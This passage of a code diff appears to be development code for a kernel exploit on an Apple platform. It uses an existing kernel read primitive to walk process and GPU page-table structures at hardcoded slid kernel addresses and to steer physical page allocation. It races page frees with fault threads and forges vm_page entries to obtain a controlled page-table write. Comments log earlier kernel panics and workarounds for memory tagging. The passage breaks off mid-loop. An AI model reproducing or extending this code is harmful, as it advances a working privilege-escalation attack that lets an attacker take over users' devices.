+            uint64_t proc = head, selfProc = 0;
+            for (int i = 0; proc && i < 4096; ++i) {
+                int32_t pid = -1;
+                if (!RawRead(proc + layout.procPidOffset, &pid, 4)) break;
+                if (pid == selfPid) { selfProc = proc; break; }
+                uint64_t nxt = 0; if (!RawRead(proc, &nxt, 8)) break;
+                proc = Canon47(nxt);
+            }
+            if (!selfProc) { PLog(@"self proc not found"); exit(4); }
+            uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
+            RawRead(selfProc + layout.procROOffset, &procRO, 8); procRO = Canon47(procRO);
+            RawRead(procRO + 0x8, &task, 8); task = Canon47(task);
+            RawRead(task + 0x28, &map, 8); map = Canon47(map);
+            RawRead(map + 0x58, &pmap, 8); pmap = Canon47(pmap);
+            uint64_t rootVA = 0, rootPA = 0;
+            RawRead(pmap, &rootVA, 8);
+            RawRead(pmap + 8, &rootPA, 8);
+            uint64_t delta = rootVA - rootPA;
+
+            uint32_t firstPnum = 0; uint64_t pagesEnd = 0, pagesPtr = 0;
+            RawRead(0xfffffe0007e80000ULL + slide, &firstPnum, 4);
+            RawRead(0xfffffe0007e80008ULL + slide, &pagesEnd, 8);
+            RawRead(0xfffffe0007e80010ULL + slide, &pagesPtr, 8);
+            uint32_t count = (uint32_t)((pagesEnd - pagesPtr) / 0x40);
+            uint64_t vmLo = (uint64_t)firstPnum << 14;
+            uint64_t vmHi = (uint64_t)(firstPnum + count) << 14;
+            PLog(@"ROOT delta=%#llx vm_pages=[%#llx,%#llx)", delta, vmLo, vmHi);
+
+            uint64_t guard = 0x10240000000ULL;
+            const char *genv = getenv("ALIAS_MAX_PA");
+            if (genv) { uint64_t g=0; if (sscanf(genv,"%llx",(unsigned long long*)&g)==1 && g) guard=g; }
+
+            const uint64_t tm = 0x0000ffffffffc000ULL;
+            NSString *src = @"#include <metal_stdlib>\nusing namespace metal;\n"
+              "kernel void k(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ if(g==0) o[0] ^= 0x1; }\n";
+            SEL dbs = NSSelectorFromString(@"detachBacking");
+
+            // ---- helper: read vm_page metadata for a PA, return qs/wire/fl ----
+            // vm_page stride 0x40, qword index 5 holds wire(u16)|qs(u8)|fl(u8)|busy
+            #define META32(tag, pa) do { \
+                uint64_t pn = (pa) >> 14; \
+                g_lastQ = -1; g_lastW = -1; g_lastRaw5 = 0; \
+                if ((pa) && pn >= firstPnum && pn < (uint64_t)firstPnum + count) { \
+                    uint64_t meta = pagesPtr + (pn - firstPnum) * 0x40ULL; \
+                    uint64_t r8[8]; memset(r8, 0, sizeof r8); \
+                    BOOL ok = RawRead(meta, r8, 64); \
+                    unsigned qs = (unsigned)((r8[5]>>16)&0xf); \
+                    unsigned wr = (unsigned)(r8[5]&0xffff); \
+                    unsigned fl = (unsigned)((r8[5]>>24)&0xff); \
+                    unsigned qsHi = (unsigned)((r8[5]>>20)&0xf); \
+                    g_lastQ = (int)qs; g_lastW = (int)wr; g_lastRaw5 = r8[5]; \
+                    PLog(@"META %-9s t=%llu pa=%#llx qs=%u qsHi=%u wire=%u fl=%#x ok=%d raw5=%016llx", \
+                         tag, (unsigned long long)(mach_absolute_time()/1000000ULL), \
+                         (uint64_t)(pa), qs, qsHi, wr, fl, ok, r8[5]); \
+                } else { PLog(@"META %-9s pa=%#llx OUTSIDE vm_pages", tag, (uint64_t)(pa)); } \
+            } while (0)
+
+            // ---- anchor a victim: plain Shared, GPU touched, in-guard tables ----
+            {
+                const uint64_t apVa[4] = {0xfffffe0007e817a0ULL, 0xfffffe0007e80e18ULL, 0xfffffe0007ec0c70ULL, 0xfffffe0007e80e10ULL};
+                for (int k = 0; k < 4; ++k) {
+                    uint64_t v = 0; BOOL ok = RawRead(apVa[k] + slide, &v, 8);
+                    PLog(@"APERT[%d] va=%#llx ok=%d val=%#llx minusDelta=%#llx", k, apVa[k] + slide, ok, v, v - delta);
+                }
+            }
+            id<MTLDevice> dev = nil; id<MTLCommandQueue> q = nil;
+            id<MTLBuffer> vics[4]; memset(vics, 0, sizeof vics);
+            uint64_t vpa[4]; memset(vpa, 0, sizeof vpa);
+            uint64_t vE2[4]; memset(vE2, 0, sizeof vE2);
+            uint64_t vE0[4]; memset(vE0, 0, sizeof vE0);
+            uint64_t vP2[4]; memset(vP2, 0, sizeof vP2);
+            uint32_t vL2[4]; memset(vL2, 0, sizeof vL2);
+            uint64_t vcan = 0xCAFE32323232BEEFULL;
+            int anchored = 0;
+            uint64_t anchoredRoot = 0;
+            int anchoredSlot = -1;
+            int rootAbove = 0;
+            void *rampHold[24]; memset(rampHold, 0, sizeof rampHold);
+            size_t rampTotal = 0;
+            // Pre-ramp: the GPU root page is allocated once per process (first
+            // MTLCreateSystemDefaultDevice caches the device, later attempts
+            // reuse the same slot/root). The root must already be below the
+            // physmap aperture guard on attempt 0.
+            int preChunks = 12;
+            { const char *penv = getenv("PRE_RAMP_MB"); if (penv) { int mb = atoi(penv); if (mb >= 0 && mb <= 2560) preChunks = mb / 128; } }
+            for (int k = 0; k < preChunks && k < 24; ++k) {
+                size_t chunk = 128ULL << 20;
+                void *m = mmap(NULL, chunk, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+                if (m != MAP_FAILED) { memset(m, 0x5a, chunk); rampHold[k] = m; rampTotal += chunk; }
+            }
+            PLog(@"pre-ramp held=%zuMB", rampTotal >> 20);
+            for (int attempt = 0; attempt < 24 && !anchored; ++attempt) {
+                // RAMP: hold physical pages so the kernel free list is pushed
+                // below the physmap aperture guard (GPU root pages were landing
+                // at +10.65 GiB, just above the 0x10240000000 guard).
+                if (attempt > 0 && attempt < 24 && (attempt % 4) == 0) {
+                    size_t chunk = 128ULL << 20;
+                    void *m = mmap(NULL, chunk, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+                    if (m != MAP_FAILED) { memset(m, 0x5a, chunk); rampHold[attempt] = m; rampTotal += chunk; }
+                    PLog(@"ATT%d ramp held=%zuMB", attempt, rampTotal >> 20);
+                }
+                // snapshot TTBAT BEFORE creating our device, so the ctx slot we
+                // own is identified by the before/after diff (not "highest valid",
+                // which grabs the system slot 7).
+                uint64_t TTBAT = 0;
+                RawRead(0xfffffe000b80ec48ULL + slide, &TTBAT, 8);
+                uint64_t before[128]; memset(before, 0, sizeof before);
+                for (int c = 4; c < 16; ++c) RawRead(TTBAT + (uint64_t)c * 16, &before[c*2], 16);
+
+                dev = MTLCreateSystemDefaultDevice();
+                q = [dev newCommandQueue];
+                NSError *err = nil;
+                id<MTLLibrary> lib = [dev newLibraryWithSource:src options:nil error:&err];
+                id<MTLComputePipelineState> pso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"k"] error:&err] : nil;
+                for (int i = 0; i < 4; ++i) vics[i] = nil;
+                for (int i = 0; i < 4; ++i) {
+                    vics[i] = [dev newBufferWithLength:16384 options:MTLResourceStorageModeShared];
+                    if (!vics[i]) break;
+                    for (int j = 0; j < 2048; ++j) ((uint64_t *)vics[i].contents)[j] = vcan + (uint64_t)i;
+                }
+                if (!dev) { PLog(@"ATT%d MTLCreateSystemDefaultDevice returned nil", attempt); continue; }
+                if (!vics[3]) { PLog(@"ATT%d vics alloc fail (dev=%p q=%p)", attempt, dev, q); dev=nil; q=nil; continue; }
+                if (pso) {
+                    id<MTLCommandBuffer> cb = [q commandBuffer];
+                    for (int i = 0; i < 4; ++i) {
+                        id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                        [en setComputePipelineState:pso];
+                        [en setBuffer:vics[i] offset:0 atIndex:0];
+                        [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                        [en endEncoding];
+                    }
+                    [cb commit]; [cb waitUntilCompleted];
+                }
+                uint64_t w[128]; memset(w, 0, sizeof w);
+                for (int c = 4; c < 16; ++c) RawRead(TTBAT + (uint64_t)c * 16, &w[c*2], 16);
+                int slot = -1, rule = 0;
+                // 1) newly valid slot
+                for (int c = 63; c >= 4; --c) if ((w[c*2] & 1) && !(before[c*2] & 1)) { slot = c; rule = 1; break; }
+                // 2) same slot reused but d0 changed
+                if (slot < 0)
+                    for (int c = 63; c >= 4; --c) if ((w[c*2] & 1) && w[c*2] != before[c*2]) { slot = c; rule = 2; break; }
+                // 3) fallback: highest valid in 4..63
+                if (slot < 0)
+                    for (int c = 63; c >= 4; --c) if (w[c*2] & 1) { slot = c; rule = 3; break; }
+                if (slot < 0) { PLog(@"ATT%d no valid ctx slot", attempt); dev=nil; q=nil; continue; }
+                uint64_t gpuRootPA = w[slot*2] & 0x3FFFFFFC000ULL;
+                if (gpuRootPA >= guard) { PLog(@"ATT%d root=%#llx above guard slot=%d rule=%d beforeD0=%016llx nowD0=%016llx", attempt, gpuRootPA, slot, rule, before[slot*2], w[slot*2]); dev=nil; q=nil; if (++rootAbove >= 3) break; continue; }
+                rootAbove = 0;
+                // single-entry reads (8B each) instead of full 16KB table reads:
+                // 16KB over the krw bulk transport takes ~1.4s, an 8B read ~13ms.
+                int okAll = 1;
+                for (int i = 0; i < 4 && okAll; ++i) {
+                    uint64_t gva = (uint64_t)vics[i].gpuAddress;
+                    uint64_t l0=(gva>>36)&0x7ff, l1=(gva>>25)&0x7ff, l2=(gva>>14)&0x7ff;
+                    uint64_t e0 = 0;
+                    if (!RawRead(gpuRootPA + delta + l0*8ULL, &e0, 8)) { okAll=0; break; }
+                    uint64_t p1 = e0 & tm;
+                    if ((e0&3)!=3 || p1 >= guard) { PLog(@"ATT%d V%d e0=%016llx p1=%#llx", attempt, i, e0, p1); okAll=0; break; }
+                    uint64_t e1 = 0;
+                    if (!RawRead(p1 + delta + l1*8ULL, &e1, 8)) { okAll=0; break; }
+                    uint64_t p2 = e1 & tm;
+                    if ((e1&3)!=3 || p2 >= guard) { PLog(@"ATT%d V%d e1=%016llx p2=%#llx", attempt, i, e1, p2); okAll=0; break; }
+                    uint64_t e2 = 0;
+                    if (!RawRead(p2 + delta + l2*8ULL, &e2, 8)) { okAll=0; break; }
+                    uint64_t leaf = e2 & tm;
+                    if ((e2&3)!=3 || leaf >= guard || leaf < vmLo || leaf >= vmHi) { PLog(@"ATT%d V%d e2=%016llx leaf=%#llx", attempt, i, e2, leaf); okAll=0; break; }
+                    vpa[i] = leaf;
+                    vE2[i] = e2;
+                    vE0[i] = e0;
+                    vP2[i] = p2;
+                    vL2[i] = (uint32_t)l2;
+                }
+                if (!okAll) { memset(vpa, 0, sizeof vpa); dev=nil; q=nil; continue; }
+                anchored = 1;
+                anchoredRoot = gpuRootPA;
+                anchoredSlot = slot;
+                PLog(@"ATT%d ANCHORED slot=%d root=%#llx beforeD0=%016llx nowD0=%016llx", attempt, slot, gpuRootPA, before[slot*2], w[slot*2]);
+                for (int i = 0; i < 4; ++i)
+                    PLog(@"  V%d gva=%#llx pa=%#llx", i, (uint64_t)vics[i].gpuAddress, vpa[i]);
+            }
+            if (!anchored) { PLog(@"no anchored victim"); exit(7); }
+            PLog(@"detachBacking responds=%d", (int)[vics[0] respondsToSelector:dbs]);
+
+            // PHASE4_RECON: dump the full vm_page (8 qwords) for the victims
+            // before/after GPU unpin, then scan the per-CPU allocator region
+            // (0xfffffe000b78c2c0 = x22 base in vm_page_alloc) for free-list
+            // heads (qwords pointing into the vm_pages array).
+            #define PGADDR(pa) (pagesPtr + (((pa) >> 14) - (uint64_t)firstPnum) * 0x40ULL)
+            #define DUMPPG(tag, i) do { \
+                uint64_t q[8]; memset(q, 0, sizeof q); \
+                uint64_t vpg = PGADDR(vpa[i]); \
+                BOOL ok = RawRead(vpg, q, 64); \
+                PLog(@"PG %-8s V%d t=%llu pg=%#llx ok=%d q0=%016llx q1=%016llx q2=%016llx q3=%016llx q4=%016llx q5=%016llx q6=%016llx q7=%016llx", \
+                     tag, i, (unsigned long long)(mach_absolute_time()/1000000ULL), vpg, ok, \
+                     q[0], q[1], q[2], q[3], q[4], q[5], q[6], q[7]); \
+            } while (0)
+
+            PLog(@"=== PHASE4_RECON t0 ===");
+            for (int i = 0; i < 4; ++i) { META32("t0", vpa[i]); DUMPPG("t0", i); }
+
+            int unpinned = 0;
+            for (int t = 0; t < 600 && !unpinned; ++t) {
+                META32("w", vpa[0]);
+                if (g_lastQ != 14) unpinned = 1;
+                else usleep(5000);
+            }
+            PLog(@"### unpinned=%d at t=%llu", unpinned, (unsigned long long)(mach_absolute_time()/1000000ULL));
+            for (int i = 0; i < 4; ++i) DUMPPG("unpin", i);
+            {
+                PLog(@"F80 V0 gva=%#llx l0=%llu root=%#llx",
+                     (uint64_t)vics[0].gpuAddress,
+                     ((uint64_t)vics[0].gpuAddress >> 36) & 0x7ff,
+                     anchoredRoot);
+                for (int i = 0; i < 64; ++i) {
+                    uint64_t v = 0;
+                    RawRead(anchoredRoot + delta + (uint64_t)i * 8, &v, 8);
+                    if (v) PLog(@"F80 root[%d]=%016llx", i, v);
+                }
+                uint64_t TTBAT2 = 0, slotD0 = 0;
+                RawRead(0xfffffe000b80ec48ULL + slide, &TTBAT2, 8);
+                RawRead(TTBAT2 + (uint64_t)anchoredSlot * 16, &slotD0, 8);
+                uint64_t newRoot = slotD0 & 0x3FFFFFFC000ULL;
+                PLog(@"F80 now slot=%d d0=%016llx newRoot=%#llx (old=%#llx)",
+                     anchoredSlot, slotD0, newRoot, anchoredRoot);
+                uint64_t gva = (uint64_t)vics[0].gpuAddress;
+                uint64_t nl0=(gva>>36)&0x7ff, nl1=(gva>>25)&0x7ff, nl2=(gva>>14)&0x7ff;
+                uint64_t ne0=0, ne1=0, ne2=0;
+                RawRead(newRoot + delta + nl0*8, &ne0, 8);
+                uint64_t np1 = ne0 & tm;
+                if ((ne0&3)==3 && np1 < guard) RawRead(np1 + delta + nl1*8, &ne1, 8);
+                uint64_t np2 = ne1 & tm;
+                if ((ne1&3)==3 && np2 < guard) RawRead(np2 + delta + nl2*8, &ne2, 8);
+                PLog(@"F80 newwalk l0=%llu ne0=%016llx ne1=%016llx ne2=%016llx leaf=%#llx vpa0=%#llx",
+                     nl0, ne0, ne1, ne2, ne2 & tm, vpa[0]);
+            }
+
+            // PHASE4_FORGE29: fast unpin -> wait FTE rd==0 && wx==0 ->
+            // release -> write-fault workers -> catch allocation; no head
+            // push (qs=3 push corrupts the laundry queue). FTE oracle checks
+            // whether SPTM retypes to XNU_PAGE_TABLE (0x14) at wx=0.
+            uint64_t fpn = vpa[0] >> 14;
+            uint64_t fteAddr = 0xfffffdf000000000ULL + (fpn - 0x4001293ULL) * 16ULL;
+            #define FTE29(tag) do { \
+                uint64_t fw[2]; memset(fw, 0, sizeof fw); \
+                BOOL fok = RawRead(fteAddr, fw, 16); \
+                PLog(@"F29 %-5s t=%llu qs=%d wire=%d ok=%d type=%u rd=%u wx=%u w0=%016llx w1=%016llx", \
+                     tag, (unsigned long long)(mach_absolute_time()/1000000ULL), \
+                     g_lastQ, g_lastW, fok, \
+                     (unsigned)((fw[0] >> 16) & 0xff), \
+                     (unsigned)(fw[1] & 0xffffffff), \
+                     (unsigned)((fw[1] >> 32) & 0xffffffff), fw[0], fw[1]); \
+            } while (0)
+            {
+                uint64_t g0 = 0, g1 = 0;
+                BOOL ok0 = RawRead(0xfffffe0007eb8e70ULL + slide, &g0, 8);
+                BOOL ok1 = RawRead(0xfffffe0007eb8e78ULL + slide, &g1, 8);
+                PLog(@"F90 slide=%#llx global=%016llx/%016llx ok=%d/%d pmap=%#llx rootPA=%#llx rootVA=%#llx",
+                     slide, g0, g1, ok0, ok1, pmap, rootPA, rootVA);
+                // ---- F91: MTE tag verification for pmap reads.
+                // run92 panic: "Kernel tag check fault (expected tagged
+                // address: 0xf2fffe1e3a8e6530)", far=0xfffffe1e3a8e6530 — the
+                // stored pmap pointer carries an MTE tag (bits 59:56 = 2) and
+                // the old F91 stripped it, so the kernel load tag-mismatched.
+                // Keep the tagged pointer and read pmap fields with it. ----
+                if (getenv("F91") != NULL) {
+                    uint64_t tag = (pmap >> 56) & 0xf;
+                    uint64_t pmapNoTag = (pmap & ~0x0F00000000000000ULL) | 0x0F00000000000000ULL;
+                    uint64_t stripped = Strip(pmap);
+                    PLog(@"F91 begin pmap=%#llx tag=%#llx untagged=%#llx xpacd=%#llx",
+                         pmap, tag, pmapNoTag, stripped);
+                    uint64_t r0 = 0, r8 = 0;
+                    BOOL okr0 = RawRead(pmap, &r0, 8);
+                    BOOL okr8 = RawRead(pmap + 8, &r8, 8);
+                    PLog(@"F91 tagged root ok=%d/%d rootVA=%#llx rootPA=%#llx (want %#llx/%#llx)",
+                         okr0, okr8, r0, r8, rootVA, rootPA);
+                    uint64_t v1b0 = 0, v1b8 = 0, v100 = 0, v120 = 0;
+                    BOOL ok1b0 = RawRead(pmap + 0x1b0, &v1b0, 8);
+                    BOOL ok1b8 = RawRead(pmap + 0x1b8, &v1b8, 8);
+                    BOOL ok100 = RawRead(pmap + 0x100, &v100, 8);
+                    BOOL ok120 = RawRead(pmap + 0x120, &v120, 8);
+                    PLog(@"F91 pmap+1b0 ok=%d val=%016llx", ok1b0, v1b0);
+                    PLog(@"F91 pmap+1b8 ok=%d val=%016llx", ok1b8, v1b8);
+                    PLog(@"F91 pmap+100 ok=%d val=%016llx", ok100, v100);
+                    PLog(@"F91 pmap+120 ok=%d val=%016llx", ok120, v120);
+                    PLog(@"F91 done");
+                    UATWriteReport(@"stage3_unpin32.log");
+                    exit(0);
+                }
+            }
+            META32("pre", vpa[0]);
+            FTE29("pre");
+            {
+                uint64_t rpn = rootPA >> 14;
+                uint64_t rfte = 0xfffffdf000000000ULL + (rpn - 0x4001293ULL) * 16ULL;
+                uint64_t rw[2]; memset(rw, 0, sizeof rw);
+                BOOL rok = RawRead(rfte, rw, 16);
+                PLog(@"F29 CAL rootPA=%#llx rfte=%#llx ok=%d w0=%016llx w1=%016llx type=%u rd=%u wx=%u",
+                     rootPA, rfte, rok, rw[0], rw[1],
+                     (unsigned)((rw[0] >> 16) & 0xff),
+                     (unsigned)(rw[1] & 0xffffffff),
+                     (unsigned)((rw[1] >> 32) & 0xffffffff));
+            }
+            int zeroRef = 0;
+            for (int w = 0; w < 60; ++w) {
+                uint64_t fw[2]; memset(fw, 0, sizeof fw);
+                RawRead(fteAddr, fw, 16);
+                uint32_t rd = (uint32_t)(fw[1] & 0xffffffff);
+                uint32_t wx = (uint32_t)(fw[1] >> 32);
+                if (rd == 0 && wx == 0) { zeroRef = 1; break; }
+                usleep(2000);
+            }
+            PLog(@"F29 zeroRef=%d t=%llu", zeroRef,
+                 (unsigned long long)(mach_absolute_time()/1000000ULL));
+            memset((void *)g_f15cnt, 0, sizeof g_f15cnt);
+            g_f15run = 1;
+            pthread_t fth[6];
+            for (int t = 0; t < 6; ++t)
+                pthread_create(&fth[t], NULL, F15FaultThread, (void *)(intptr_t)t);
+            usleep(1000);
+            if (vics[0] && vics[0].contents) memset(vics[0].contents, 0, 16384);
+            NSUInteger ps = 0;
+            if ([vics[0] respondsToSelector:@selector(setPurgeableState:)])
+                ps = [vics[0] setPurgeableState:MTLPurgeableStateEmpty];
+            PLog(@"F29 purge=%lu t=%llu", (unsigned long)ps,
+                 (unsigned long long)(mach_absolute_time()/1000000ULL));
+            vics[0] = nil;
+            for (int k = 0; k < 80; ++k) {
+                META32("f29", vpa[0]);
+                if (g_lastQ == 1 && g_lastW >= 1) {
+                    g_f15run = 0;   // stop workers now: keep the mapping/L3 table
+                    FTE29("hit0");
+                    uint64_t hc[8]; memset(hc, 0, sizeof hc);
+                    RawRead(vpa[0] + delta, hc, 64);
+                    PLog(@"F29 CONTENT %016llx %016llx %016llx %016llx %016llx %016llx %016llx %016llx",
+                         hc[0], hc[1], hc[2], hc[3], hc[4], hc[5], hc[6], hc[7]);
+                    usleep(20000);
+                    FTE29("hit1");
+                    break;
+                }
+                if (g_lastQ == 12) break;
+                usleep(2000);
+            }
+            g_f15run = 0;
+            for (int t = 0; t < 6; ++t) pthread_join(fth[t], NULL);
+            FTE29("keep");
+            uint64_t kc[8]; memset(kc, 0, sizeof kc);
+            RawRead(vpa[0] + delta, kc, 64);
+            PLog(@"F29 KEEP CONTENT %016llx %016llx %016llx %016llx %016llx %016llx %016llx %016llx",
+                 kc[0], kc[1], kc[2], kc[3], kc[4], kc[5], kc[6], kc[7]);
+            for (int t = 0; t < 6; ++t)
+                PLog(@"F29 last[%d]=%#llx cnt=%ld", t, (uint64_t)g_f15last[t], g_f15cnt[t]);
+            // ---- PHASE 7.4/7.5: controllable PTE write into entry 1000 ----
+            uint64_t fw2[2]; memset(fw2, 0, sizeof fw2);
+            RawRead(fteAddr, fw2, 16);
+            unsigned typeNow = (unsigned)((fw2[0] >> 16) & 0xff);
+            uint64_t pte0 = kc[0];
+            PLog(@"F74 typeNow=%u pte0=%016llx", typeNow, pte0);
+            if (typeNow != 20 || pte0 == 0) {
+                PLog(@"F74 skip (type=%u pte0=%016llx)", typeNow, pte0);
+                FTE29("post");
+                PLog(@"FORGE29 done");
+                PLog(@"STAGE3_UNPIN32 done");
+                UATWriteReport(@"stage3_unpin32.log");
+                exit(0);
+            }
+            // ---- F85 (read-only): per-CPU pmap state from offline kernelcache
+            // analysis of boot-CPU init (0xfffffe000b4948f0..0xb494940):
+            //   cpu_data[0]  = 0xfffffe000b8e9c40 + slide, +0x1b8 -> S
+            //   percpu array = 0xfffffe000b7d15f0 + slide, 16B/cpu, +8 -> S
+            //   S+0x8f8 cached PTE ptr, S+0x900 remaining count, S+0x8e8 list,
+            //   S+0x30 back-pointer to cpu_data.
+            {
+                PLog(@"F85 begin slide=%#llx", slide);
+                uint64_t v = 0;
+                BOOL ok;
+                PLog(@"F85 r1 %#llx", 0xfffffe000b80ec48ULL + slide);
+                ok = RawRead(0xfffffe000b80ec48ULL + slide, &v, 8);
+                PLog(@"F85 r1 ok=%d %#llx", ok, v);
+                PLog(@"F85 r2 %#llx", 0xfffffe000b7d15f0ULL + slide);
+                ok = RawRead(0xfffffe000b7d15f0ULL + slide, &v, 8);
+                PLog(@"F85 r2 ok=%d %#llx", ok, v);
+                for (int c = 0; c < 8; ++c) {
+                    uint64_t a = 0xfffffe000b7d15f0ULL + slide + (uint64_t)c * 16;
+                    uint64_t v0 = 0, v1 = 0;
+                    BOOL ok0 = RawRead(a, &v0, 8), ok1 = RawRead(a + 8, &v1, 8);
+                    PLog(@"F85 arr[%d] ok=%d/%d v0=%016llx v1=%#llx", c, ok0, ok1, v0, v1);
+                    if (getenv("F85DEREF") && ok1 && v1 >= 0xfffffe000ba24000ULL + slide && v1 < 0xffffff0000000000ULL) {
+                        uint64_t p = 0, cnt = 0, q = 0, bk = 0, off = 0;
+                        RawRead(v1 + 0x8f8, &p, 8);
+                        RawRead(v1 + 0x900, &cnt, 8);
+                        RawRead(v1 + 0x8e8, &q, 8);
+                        RawRead(v1 + 0x30, &bk, 8);
+                        if (bk >= 0xfffffe000ba24000ULL + slide && bk < 0xffffff0000000000ULL)
+                            RawRead(bk + 0x1b0, &off, 8);
+                        PLog(@"F85 S%d=%#llx pte=%#llx cnt=%llu q8e8=%016llx back=%#llx cd1b0=%#llx",
+                             c, v1, p, cnt, q, bk, off);
+                    }
+                }
+                // r3 (0xfffffe000b792710+slide) and r4 (0xfffffe000b8e9c40+slide)
+                // fault on device (run103/104): those pages are unmapped.
+                if (getenv("F85CD") != NULL) {
+                    uint64_t cd = 0xfffffe000b8e9c40ULL + slide;
+                    uint64_t s0 = 0;
+                    BOOL oks0 = RawRead(cd + 0x1b8, &s0, 8);
+                    PLog(@"F85 cpu_data0=%#llx S=%#llx ok=%d", cd, s0, oks0);
+                }
+            }
+            // ---- F86: controlled PTE write via forged vm_page (7.4/7.5).
+            // 1) bisect the worker block whose L3 table is vpa[0] by faulting
+            //    fresh entry indices; 2) learn which per-CPU free list the
+            //    anon fault pops from; 3) forge vm_page(vpa[1]) into that list
+            //    and fault -> kernel pmap_enter maps PA=vpa[1] into P. ----
+            if (getenv("F86") != NULL) {
+                const uint64_t hoff[5] = {0x20, 0x28, 0x30, 0x38, 0x40};
+                uint64_t pcpu = 0xfffffe000b78c2c0ULL + slide;
+                uint64_t wb[8]; int nw = 0;
+                for (int t = 0; t < 6; ++t) {
+                    uint64_t p = (uint64_t)g_f15last[t];
+                    if (!p) continue;
+                    int dup = 0;
+                    for (int j = 0; j < nw; ++j) if (wb[j] == p) dup = 1;
+                    if (dup) continue;
+                    wb[nw++] = p;
+                }
+                signal(SIGSEGV, F86SegvHandler);
+                int nw2 = 0;
+                for (int j = 0; j < nw; ++j) {
+                    if (sigsetjmp(g_f86jb, 1) == 0) {
+                        g_f86jb_ok = 1;
+                        *(volatile char *)wb[j] = 0x11;
+                        g_f86jb_ok = 0;
+                        wb[nw2++] = wb[j];
+                    } else {
+                        g_f86jb_ok = 0;
+                        PLog(@"F86 skip unmapped wb=%#llx", wb[j]);
+                    }
+                }
+                nw = nw2;
+                PLog(@"F86 begin pcpu=%#llx nw=%d wb0=%#llx wb1=%#llx wb2=%#llx wb3=%#llx wb4=%#llx wb5=%#llx",
+                     pcpu, nw, wb[0], wb[1], wb[2], wb[3], wb[4], wb[5]);
+                int nb = nw * 512;
+                static int cand[4096], nextc[4096];
+                int nc = nb;
+                for (int i = 0; i < nb; ++i) cand[i] = i;
+                int round = 0;
+                while (nc > 1 && round < 14) {
+                    int half = nc / 2;
+                    uint64_t idx = 2047ULL - (uint64_t)round;
+                    for (int i = 0; i < half; ++i) {
+                        int b = cand[i];
+                        uint64_t va = wb[b / 512] + (uint64_t)(b % 512) * 0x2000000ULL + idx * 16384ULL;
+                        if (sigsetjmp(g_f86jb, 1) == 0) {
+                            g_f86jb_ok = 1;
+                            *(volatile char *)va = 0x11;
+                            g_f86jb_ok = 0;
+                        } else {
+                            g_f86jb_ok = 0;
+                            PLog(@"F86 segv at va=%#llx (skipped)", va);
+                        }
+                    }
+                    usleep(1000);
+                    uint64_t v = 0;
+                    RawRead(vpa[0] + delta + idx * 8ULL, &v, 8);
+                    int nn = 0;
+                    if (v) { for (int i = 0; i < half; ++i) nextc[nn++] = cand[i]; }
+                    else   { for (int i = half; i < nc; ++i) nextc[nn++] = cand[i]; }
+                    memcpy(cand, nextc, (size_t)nn * sizeof(int));
+                    nc = nn;
+                    PLog(@"F86 bisect round=%d idx=%llu v=%016llx nc=%d head=%d", round, idx, v, nc, nc ? cand[0] : -1);
+                    ++round;
+                }
+                int blk = nc ? cand[0] : -1;
+                PLog(@"F86 block=%d (w=%d k=%d)", blk, blk / 512, blk % 512);
+                if (blk >= 0) {
+                    uint64_t base = wb[blk / 512] + (uint64_t)(blk % 512) * 0x2000000ULL;
+                    // F86 v4: target the faulting thread's own per-CPU block.
+                    // vm_page_alloc takes the list head from the CURRENT CPU's
+                    // block (pcpu + [tpidr+0x1b0]>>16). Pin the main thread to
+                    // a single CPU with thread_policy_set, then read only that
+                    // CPU's five heads. Forge vm_page(vpa[1]) there and fault.
+                    thread_affinity_policy_data_t ap = { 0 };
+                    int pinCpu = -1;
+                    if (getenv("F86CPU")) pinCpu = atoi(getenv("F86CPU"));
+                    int okpin = 0;
+                    if (pinCpu >= 0) {
+                        ap.affinity_tag = pinCpu + 1;
+                        okpin = thread_policy_set(mach_thread_self(), THREAD_AFFINITY_POLICY,
+                                                  (thread_policy_t)&ap, THREAD_AFFINITY_POLICY_COUNT);
+                    }
+                    PLog(@"F86 pinCpu=%d okpin=%d", pinCpu, okpin);
+                    uint64_t pb = pcpu;
+                    PLog(@"F86 v68 pagesPtr=%#llx pagesEnd=%#llx", pagesPtr, pagesEnd);
+                    // ---- v76: race the +0x38 refill with a concurrent fault
+                    // spinner.  Main thread runs krw_kmax64(+0x38, X) (~1s);
+                    // a spinner thread continuously faults fresh L3 entries, so
+                    // the moment the atomic max store lands with slot==X the
+                    // next fault pops X.  X = the free page in the +0x30
+                    // single-slot (q0/q2/q3 == 0, qs 3/4, FTE rd=wx=0), which
+                    // we detach first with kzero64(+0x30).
+                    {
+                        #define F86PG(pa) (pagesPtr + (((pa) >> 14) - (uint64_t)firstPnum) * 0x40ULL)
+                        #define F86PA_OF(vg) (((((vg) - pagesPtr) / 0x40ULL) + (uint64_t)firstPnum) << 14)
+                        #define F86FTE(pa) (0xfffffdf000000000ULL + ((((pa) >> 14) - 0x4001293ULL) * 16ULL))
+                        const uint64_t tableMask = 0x0000ffffffffc000ULL;
+                        uint64_t X = 0, XPA = 0;
+                        // v77: pick the HIGHEST-address clean free page in the
+                        // top of the vm_page array (q0/q2/q3==0, qs 3/4,
+                        // FTE rd=wx=0) so kmax64 beats any refill value.
+                        {
+                            // v77b: use the highest-PA page we mapped ourselves
+                            // (32MB mmap, page table walk -> PA), whose vm_page
+                            // is near pagesEnd and whose q_state is 9/11 with
+                            // q0/q2/q3 links (inactive queue) -- NOT clean, so
+                            // instead scan the array top for a free page.
+                            // Fall back: scan a 4MB window from the top using
+                            // 1MB reads via RawRead of 64B pages, skipping
+                            // unreadable holes.
+                            uint64_t top = pagesEnd;
+                            int scanned = 0;
+                            for (int i = 0; i < 512 && !X; ++i) {
+                                uint64_t vg = top - (uint64_t)(i + 1) * 0x40ULL;
+                                if (vg < pagesPtr) break;
+                                uint64_t q[8]; memset(q, 0, sizeof q);
+                                if (!RawRead(vg, q, 64)) continue;
+                                ++scanned;
+                                unsigned qs = (unsigned)((q[5] >> 16) & 0xf);
+                                if (!((qs == 3 || qs == 4) && q[0] == 0 && q[2] == 0 && q[3] == 0)) continue;
+                                uint64_t pa = F86PA_OF(vg);
+                                uint64_t fw[2] = {0, 0}; RawRead(F86FTE(pa), fw, 16);
